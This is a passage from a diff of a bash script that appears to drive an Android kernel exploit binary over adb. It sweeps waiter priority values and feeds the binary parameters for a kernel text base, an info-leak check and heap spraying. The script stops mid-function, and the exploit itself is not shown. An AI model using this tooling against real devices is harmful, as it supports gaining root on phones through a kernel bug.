@@ -1,8 +1,8 @@
 #!/bin/bash
 # 扫 waiter->prio ∈ {100,110,120,130,139}，判据：崩溃 pc 偏移是否随 prio 变化
-ADB="adb -s 192.168.31.142:5555"; BIN=${BIN:-/data/deepseek_harness_projects/dsh-go-repos/tmp/root/bin/glf.p45}
+ADB="adb -s <dev>:5555"; BIN=${BIN:-/data/deepseek_harness_projects/dsh-go-repos/tmp/root/bin/glf.p45}
 BASE="G12_TEXT_BASE=0xffffff8008080000 G12_LEAK_VERIFY=1 G12_W_TIMEOUT_MS=3000 G12_W_TIMEOUT_ABS=1 G12_RQ_DELAY_MS=50 G12_CLEAN_PS=1 G12_PS_NFDS=320 G12_PS_MARK=1 G12_MC_TASKREL=0x800 G12_T2_DELAY=500 G12_TRIG_N=1 G12_PARK_FOREVER=1 G12_NO_EXIT=1 G12_SPRAY_LOOP=3 G12_MARK_SD=1"
-up(){ for i in $(seq 1 80); do timeout 8 $ADB connect 192.168.31.142:5555 >/dev/null 2>&1
+up(){ for i in $(seq 1 80); do timeout 8 $ADB connect <dev>:5555 >/dev/null 2>&1
   U=$(timeout 8 $ADB shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r'); [ -n "$U" ] && [ "$U" -gt 15 ] 2>/dev/null && { echo "$U"; return 0; }; sleep 10; done; return 1; }
 one(){
   local P=$1
